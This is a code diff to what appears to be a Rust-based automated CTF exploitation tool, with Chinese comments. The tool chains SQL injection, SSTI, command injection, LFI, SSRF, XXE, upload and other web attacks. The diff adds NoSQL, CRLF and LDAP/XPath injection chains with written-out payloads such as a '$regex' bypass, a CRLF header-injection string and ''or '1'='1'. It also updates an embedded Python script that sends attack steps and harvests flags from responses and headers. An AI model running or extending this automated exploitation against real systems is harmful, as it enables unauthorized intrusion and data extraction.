@@ -1,4 +1,4 @@
-//! SQLi + Web 全链一把梭状态机（beta1 SQLi 闭环 + beta2 SSTI/cmd/LFI/SSRF/XXE/upload/noalnum/盲注全自动）。
+//! SQLi + Web 全链一把梭状态机（beta1 SQLi 闭环 + beta2 SSTI/cmd/LFI/SSRF/XXE/upload/noalnum/Web 注入链全自动）。
 //!
 //! 链路：投递 URL/参数 → orderby_probe 探列数 → union_probe 找回显列
 //!      → union_extract tables → union_extract columns(逐表) → union_extract data → flag 正则
@@ -155,7 +155,7 @@ pub struct Session {
     /// 当前待选分支（option id → option），与 ws.decision 同步
     pub pending: BTreeMap<String, BranchOption>,
     pub exp_path: Option<PathBuf>,
-    /// beta2：当前一把梭的链（sqli / sqli_bool / sqli_time / sqli_err / xss / ssti / cmd / lfi / ssrf / xxe / upload / noalnum）
+    /// beta2+：当前一把梭的链（sqli / sqli_bool / sqli_time / sqli_err / xss / ssti / cmd / lfi / ssrf / xxe / upload / noalnum / nosql / crlf / hdr）
     pub active_chain: Option<String>,
     /// beta2：已尝试过的分支方案 id（避免反复给同一个方案，2–3 个试完就停）
     pub tried_options: Vec<String>,
@@ -1129,7 +1129,7 @@ impl Session {
             self.web_options = options.cloned().unwrap_or_default();
             return self.oneclick_sqli(url, param, quote, comment);
         }
-        const CHAINS: [&str; 11] = ["sqli_bool", "sqli_time", "sqli_err", "xss", "ssti", "cmd", "lfi", "ssrf", "xxe", "upload", "noalnum"];
+        const CHAINS: [&str; 14] = ["sqli_bool", "sqli_time", "sqli_err", "xss", "ssti", "cmd", "lfi", "ssrf", "xxe", "upload", "noalnum", "nosql", "crlf", "hdr"];
         if !CHAINS.contains(&chain) {
             return SqliOutcome::Failed {
                 message: format!("未知 Web 链：{chain}（可选：sqli / {}）", CHAINS.join(" / ")),
@@ -2573,6 +2573,14 @@ STEPS = __STEPS__
 FLAG_RE = re.compile(r"(?i)(?:flag|ctf|key|nss|isctf|dasctf|ctfhub|sctf|suctf|n1ctf|lilctf|newstar|buaa|hgame|geek|nctf|sekaictf|buckeye)\{[^}\r\n]{1,200}\}")
 
 
+class _NoRedirect(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        return None
+
+
+OPENER = urllib.request.build_opener(_NoRedirect())
+
+
 def fetch(step):
     url = step.get("url", "")
     method = (step.get("method") or "GET").upper()
@@ -2585,20 +2593,21 @@ def fetch(step):
             headers["Content-Type"] = "application/x-www-form-urlencoded"
     req = urllib.request.Request(url, data=data, headers=headers, method=method)
     try:
-        with urllib.request.urlopen(req, timeout=15) as r:
-            return r.read().decode("utf-8", "replace")
+        with OPENER.open(req, timeout=15) as r:
+            return r.status, r.read().decode("utf-8", "replace"), dict(r.headers)
     except urllib.error.HTTPError as e:
-        return e.read().decode("utf-8", "replace")
+        return e.code, e.read().decode("utf-8", "replace"), dict(e.headers or {})
     except Exception as e:
-        return "ERROR: %s" % e
+        return 0, "ERROR: %s" % e, {}
 
 
 def main():
     flags = []
     for i, step in enumerate(STEPS, 1):
         print("[*] 步骤 %d: %s %s" % (i, step.get("method", "GET"), step.get("url", "")))
-        text = fetch(step)
-        for m in FLAG_RE.finditer(text):
+        status, text, headers = fetch(step)
+        hay = text + "\n" + "\n".join("%s: %s" % (k, v) for k, v in headers.items())
+        for m in FLAG_RE.finditer(hay):
             if m.group(0) not in flags:
                 flags.append(m.group(0))
     if flags:
@@ -2670,7 +2679,7 @@ struct ChainSpec {
 }
 
 fn chain_spec(id: &str) -> ChainSpec {
-    let specs: [ChainSpec; 8] = [
+    let specs: [ChainSpec; 11] = [
         ChainSpec {
             id: "xss", title: "XSS 跨站脚本", scan: "xss_scan", exploit: "xss_exploit",
             defaults: &[],
@@ -2718,6 +2727,24 @@ fn chain_spec(id: &str) -> ChainSpec {
             defaults: &[("cmd", "cat /flag")],
             alt: &[("cmd", "cat /flag")],
             rescan: &[("param", "code")],
+        },
+        ChainSpec {
+            id: "nosql", title: "NoSQL 注入绕过", scan: "nosql_scan", exploit: "nosql_exploit",
+            defaults: &[],
+            alt: &[("payload", "{\"$regex\":\".*\"}")],
+            rescan: &[("param", "user")],
+        },
+        ChainSpec {
+            id: "crlf", title: "CRLF 响应头注入", scan: "crlf_scan", exploit: "crlf_exploit",
+            defaults: &[],
+            alt: &[("payload", "%250d%250aX-Boss: 1%0d%0aX-Injected: W7XK")],
+            rescan: &[("all-params", "true")],
+        },
+        ChainSpec {
+            id: "hdr", title: "HDR · LDAP/XPath 注入", scan: "hdr_scan", exploit: "hdr_exploit",
+            defaults: &[],
+            alt: &[("kind", "xpath"), ("payload", "' or '1'='1")],
+            rescan: &[("all-params", "true")],
         },
     ];
     specs
